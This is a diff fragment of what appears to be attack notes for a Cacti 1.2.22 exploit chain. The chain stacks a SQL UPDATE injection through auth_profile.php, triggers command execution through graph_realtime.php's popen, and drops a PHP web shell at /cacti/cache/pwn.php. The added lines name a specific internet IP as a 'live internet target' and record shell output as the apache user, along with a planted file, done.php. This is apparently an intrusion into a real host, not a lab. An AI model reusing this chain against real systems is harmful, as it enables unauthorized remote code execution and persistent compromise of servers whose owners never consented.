@@ -23,3 +23,17 @@ POST /cacti/auth_profile.php?action=update_data                -> value=1;UPDATE
 GET  /cacti/graph_view.php?action=preview&clear=1              -> stacked UPDATE executes
 GET  /cacti/graph_realtime.php?action=init&local_graph_id=250  -> popen(arg1)
 GET  /cacti/cache/pwn.php?c=id                                 -> php webshell, uid=48(apache)
+# live internet target http://103.86.200.7:8080/cacti (Cacti 1.2.22, apache)
+
+$ id
+uid=48(apache) gid=48(apache) groups=48(apache)
+
+$ hostname
+7dcc9ab226da
+
+$ cat /cacti/include/cacti_version
+1.2.22
+
+$ ls -l /cacti/cache/done.php
+-rw-r--r-- 1 apache apache 206 Nov 27 21:38 /cacti/cache/done.php
+
